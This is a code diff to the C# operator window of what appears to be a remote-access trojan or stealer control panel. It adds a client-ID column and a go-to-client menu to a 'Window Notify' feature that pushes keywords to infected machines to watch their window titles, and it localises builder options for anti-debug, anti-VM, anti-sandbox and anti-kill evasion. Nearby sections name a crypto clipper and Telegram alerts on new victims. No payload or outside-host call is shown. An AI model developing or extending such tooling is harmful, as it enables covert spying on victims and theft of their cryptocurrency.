@@ -394,6 +394,7 @@ public partial class ServerWindow : ThemedWindow
         public string Keyword    { get; set; } = "";
         public string Connection { get; set; } = "";
         public string Window     { get; set; } = "";
+        public string ClientId   { get; set; } = "";
     }
 
     // ── Crypto Clipper (global — applies to all clients) ────────────────────────
@@ -580,7 +581,8 @@ public partial class ServerWindow : ThemedWindow
             User       = user,
             Keyword    = data.Keyword,
             Connection = client != null ? "Online" : "?",
-            Window     = data.Title
+            Window     = data.Title,
+            ClientId   = clientId,
         };
         _winNotifyEntries.Insert(0, entry);
 
@@ -669,17 +671,47 @@ public partial class ServerWindow : ThemedWindow
         {
             bool enabled = WinNotifyEnabled.IsChecked == true;
             SetWinNotifyKeywordsLocked(enabled);
-            if (enabled && _server != null)
+            if (_server != null)
             {
                 var clients = _server.ConnectedClients.Keys.ToList();
                 if (clients.Count > 0)
-                    _ = Task.Run(async () => { foreach (var id in clients) await SendWindowNotifyKeywords(id); });
+                {
+                    if (enabled)
+                        _ = Task.Run(async () => { foreach (var id in clients) await SendWindowNotifyKeywords(id); });
+                    else
+                        _ = Task.Run(async () => { foreach (var id in clients) await SendEmptyWinNotifyKeywords(id); });
+                }
             }
         }
         SaveConfig();
     }
 
-    private void ClearWinNotifyLog_Click(object sender, RoutedEventArgs e) => _winNotifyEntries.Clear();
+    private async Task SendEmptyWinNotifyKeywords(string clientId)
+    {
+        if (_server == null) return;
+        await _server.SendToClient(clientId, new Packet
+        {
+            Type = PacketType.WindowNotifyKeywords,
+            Data = Newtonsoft.Json.JsonConvert.SerializeObject(new { Keywords = Array.Empty<string>() })
+        });
+    }
+
+    private void ClearWinNotifyLog_Click(object sender, RoutedEventArgs e)
+    {
+        if (GridWinNotify.SelectedItem is WinNotifyEntry sel)
+            _winNotifyEntries.Remove(sel);
+    }
+
+    private void WinNotifyGoToClient_Click(object sender, RoutedEventArgs e)
+    {
+        if (GridWinNotify.SelectedItem is not WinNotifyEntry entry || string.IsNullOrEmpty(entry.ClientId)) return;
+        var client = _onlineClients.FirstOrDefault(c => c.Id == entry.ClientId);
+        if (client == null) return;
+        if (NavOnline != null) NavOnline.IsChecked = true;
+        GridClients.SelectedItem = client;
+        GridClients.ScrollIntoView(client);
+        GridClients.Focus();
+    }
 
     // ── Server-side Telegram notification (global counter) ──────────────────────
     // Fires when a brand-new HWID connects — uses the server's DataStore count
@@ -1413,17 +1445,19 @@ public partial class ServerWindow : ThemedWindow
     {
         var row = FindVisualAncestor<DataGridRow>(e.OriginalSource as DependencyObject);
         if (row == null) return;
-        if (row.IsSelected)
+
+        bool ctrl = (System.Windows.Input.Keyboard.Modifiers & System.Windows.Input.ModifierKeys.Control) != 0;
+        if (ctrl)
         {
-            // Re-clicking a selected row deselects it
-            row.IsSelected = false;
-            e.Handled = true;
+            row.IsSelected = !row.IsSelected;
         }
         else
         {
+            GridClients.UnselectAll();
             row.IsSelected = true;
             GridClients.Focus();
         }
+        e.Handled = true;
     }
 
     private void GridClients_MouseRightButtonDown(object sender, System.Windows.Input.MouseButtonEventArgs e)
@@ -7886,6 +7920,26 @@ Read-Host 'Press Enter to close'
             TxtServerStatus.Text = (_server?.IsRunning == true)
                 ? Lang.Get("SERVER_LISTENING")
                 : Lang.Get("SERVER_STOPPED");
+
+        // ── Settings / builder buttons ──
+        if (BtnApplyMaxClients != null) BtnApplyMaxClients.Content = Lang.Get("BTN_APPLY");
+        if (BtnApplyDiscord    != null) BtnApplyDiscord.Content    = Lang.Get("BTN_APPLY");
+        if (BtnCheckPort       != null) BtnCheckPort.Content       = Lang.Get("BTN_CHECK");
+        if (BtnGetIp           != null) BtnGetIp.Content           = Lang.Get("BTN_GET_IP");
+        if (BtnBldSave         != null) BtnBldSave.Content         = Lang.Get("BTN_SAVE");
+        if (BtnBldCheckAll     != null) BtnBldCheckAll.Content     = Lang.Get("BTN_CHECK_ALL");
+
+        // ── Window Notify context menu ──
+        if (MnuWnGoToClient    != null) MnuWnGoToClient.Header    = Lang.Get("WN_GO_TO_CLIENT");
+        if (MnuWnClearSelected != null) MnuWnClearSelected.Header = Lang.Get("WN_CLEAR_SELECTED");
+
+        // ── Builder checkbox tooltips ──
+        if (BldAntiDebug   != null) BldAntiDebug.ToolTip   = Lang.Get("BLD_TT_ANTIDEBUG");
+        if (BldAntiVM      != null) BldAntiVM.ToolTip      = Lang.Get("BLD_TT_ANTIVM");
+        if (BldAntiDetect  != null) BldAntiDetect.ToolTip  = Lang.Get("BLD_TT_ANTIDETECT");
+        if (BldBlockCis    != null) BldBlockCis.ToolTip    = Lang.Get("BLD_TT_BLOCKCIS");
+        if (BldAntiSandbox != null) BldAntiSandbox.ToolTip = Lang.Get("BLD_TT_ANTISANDBOX");
+        if (BldAntiKill    != null) BldAntiKill.ToolTip    = Lang.Get("BLD_TT_ANTIKILL");
     }
 
     // Maps DataGridTextColumn instance → original English header so we can always re-match
